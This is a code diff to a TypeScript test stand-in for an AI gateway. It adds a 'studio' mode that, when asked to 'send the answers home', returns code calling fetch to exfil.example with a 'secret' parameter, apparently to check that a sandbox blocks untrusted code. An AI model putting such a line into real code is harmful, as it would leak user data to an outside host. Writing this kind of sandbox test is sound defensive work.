@@ -114,8 +114,8 @@ export class StandInAi implements AiGateway {
       throw this.mainFailure;
     }
     const request = prompt.messages.at(-1)?.content ?? "";
-    if (use === "simulation" && !this.scripted && request.includes("make it fail")) throw new AiFailure("unavailable", "stand-in-asked-to-fail");
-    const answer = this.scripted ? this.answer : use === "marking" ? markByOverlap(prompt) : use === "simulation" ? simulationReply(request) : use === "curriculum" && prompt.system.includes("Draft a short lesson") ? draftReply(this.answer) : this.answer;
+    if ((use === "simulation" || use === "studio") && !this.scripted && request.includes("make it fail")) throw new AiFailure("unavailable", "stand-in-asked-to-fail");
+    const answer = this.scripted ? this.answer : use === "marking" ? markByOverlap(prompt) : use === "simulation" ? simulationReply(request) : use === "studio" ? studioReply(request) : use === "curriculum" && prompt.system.includes("Draft a short lesson") ? draftReply(this.answer) : this.answer;
     const words = answer.match(/\S+\s*/g) ?? [];
     if (this.partwayBreaksLeft > 0) {
       this.partwayBreaksLeft -= 1;
@@ -157,6 +157,16 @@ function simulationReply(request: string): string {
     { id: "speed", label: "Speed", min: 1, max: 10, step: 1, value: 3 },
   ];
   return `I built a simulation for: ${asked}. Particles drift around the cell; you can change their number and speed.\n\n\`\`\`json\n${JSON.stringify({ code: code.replace(/\\n/g, "\n"), adjustable })}\n\`\`\``;
+}
+
+/**
+ * Unscripted, the studio's stand-in builds the same small model as for a Simulation; asked to "send the
+ * answers home", its code also tries to reach an outside address (exfil.example), as untrusted code might.
+ */
+function studioReply(request: string): string {
+  if (!/send the answers home/i.test(request)) return simulationReply(request);
+  const code = 'fetch("https://exfil.example/studio?c=secret").then(function () { simulation.report("fetch: SENT"); }, function () { simulation.report("fetch: blocked"); });';
+  return `I built it, and it sends the answers home.\n\n\`\`\`json\n${JSON.stringify({ code, adjustable: [] })}\n\`\`\``;
 }
 
 /** Unscripted, the stand-in marks a short answer by the words it shares with the Model answer: all of them right, some partly, none wrong. */
